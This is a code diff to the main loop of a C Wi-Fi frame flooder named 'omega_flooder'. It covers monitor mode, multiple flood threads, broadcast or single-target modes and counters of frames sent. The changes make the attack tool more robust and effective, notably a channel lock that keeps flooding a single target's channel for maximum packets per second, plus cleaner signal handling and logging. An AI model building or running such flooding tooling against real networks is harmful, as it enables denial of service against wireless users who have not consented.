     safe_cmd("iw dev %s set power_save off 2>/dev/null", g_ifname);
 
     if (g_num_channels == 0) {
@@ -898,12 +1418,21 @@ int main(int argc, char *argv[]) {
 
     if (test_only) {
         int r = run_injection_test(g_ifname);
-        set_monitor_mode(g_ifname, 0);
+        cleanup_atexit();  // restore managed mode / NM / reg-domain
         return r >= 0 ? 0 : 1;
     }
 
-    signal(SIGINT, signal_handler);
-    signal(SIGTERM, signal_handler);
+    // sigaction over signal(): explicit, portable disposition with no SA_RESTART
+    // surprises. SA_RESTART keeps blocking syscalls usable across the handler.
+    struct sigaction sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = signal_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = SA_RESTART;
+    if (sigaction(SIGINT, &sa, NULL) < 0)
+        fprintf(stderr, "\x1b[33m[w] sigaction(SIGINT): %s\x1b[0m\n", strerror(errno));
+    if (sigaction(SIGTERM, &sa, NULL) < 0)
+        fprintf(stderr, "\x1b[33m[w] sigaction(SIGTERM): %s\x1b[0m\n", strerror(errno));
 
     // Best-effort realtime tuning: warn (non-fatal) if the kernel refuses.
     struct sched_param sp;
@@ -917,11 +1446,11 @@ int main(int argc, char *argv[]) {
 
     g_log = fopen("omega_flooder.log", "a");
     if (g_log) {
-        time_t t = time(NULL);
-        fprintf(g_log, "\n=== OMEGA v7: %s", ctime(&t));
-        fprintf(g_log, "IF: %s | Driver: %s | Threads: %d | Target: %s | Hold: %dms\n",
+        logline("info",
+                "event=start if=%s driver=%s threads=%d target=%s hold_ms=%d lock=%d allowlist=%d",
                 g_ifname, g_driver_name, g_num_threads,
-                g_targeted ? "SPECIFICO" : "BROADCAST", g_hold_ms);
+                g_targeted ? "specific" : "broadcast", g_hold_ms,
+                g_lock_channel, g_allowlist_active);
     }
 
     pthread_t vthread;
@@ -941,15 +1470,26 @@ int main(int argc, char *argv[]) {
         pthread_create(&threads[t], NULL, flood_thread, &ctxs[t]);
     }
 
+    // Channel lock: with a single target, --lock-channel stops hopping and
+    // stays on the target's channel for maximum useful pps. Hopping remains the
+    // default whenever there is no single target.
+    int locked = (g_lock_channel && g_targeted);
+    int lock_chan = 0;
+    if (locked) {
+        lock_chan = (g_target_channel > 0) ? g_target_channel : g_channels[0];
+        printf("\x1b[35m[!] CHANNEL LOCK: canale %d (no hopping)\x1b[0m\n", lock_chan);
+        logline("info", "event=channel_lock chan=%d", lock_chan);
+    }
+
     int c_idx = 0;
-    g_current_chan = g_channels[0];
+    g_current_chan = locked ? lock_chan : g_channels[0];
     set_channel(g_ifname, g_current_chan);
     usleep(150000);
     long long start = now_ms();
 
     while (running) {
         long long now = now_ms();
-        if ((now - start) >= g_hold_ms) {
+        if (!locked && (now - start) >= g_hold_ms) {
             g_hopping = 1;
             usleep(10000);
             c_idx++;
@@ -993,14 +1533,14 @@ int main(int argc, char *argv[]) {
     printf("\x1b[36m═══════════════════════════════════════════════\x1b[0m\n");
 
     if (g_log) {
-        time_t t = time(NULL);
-        fprintf(g_log, "=== FINE: %s", ctime(&t));
-        fprintf(g_log, "Tentati: %llu | Inviati: %llu | Falliti: %llu | Verificati: %llu\n",
-                g_total_attempted, g_total_sent, g_total_errors, g_verified_on_air);
+        logline("info", "event=summary attempted=%llu sent=%llu errors=%llu air=%llu peak_pps=%llu",
+                g_total_attempted, g_total_sent, g_total_errors, g_verified_on_air, g_peak_pps);
         fclose(g_log);
+        g_log = NULL;
     }
 
-    set_monitor_mode(g_ifname, 0);
+    cleanup_atexit();  // restore managed mode / NM / reg-domain
     printf("\x1b[32m[✓] Fatto.\x1b[0m\n");
     return 0;
 }
+#endif /* OMEGA_TEST_BUILD */
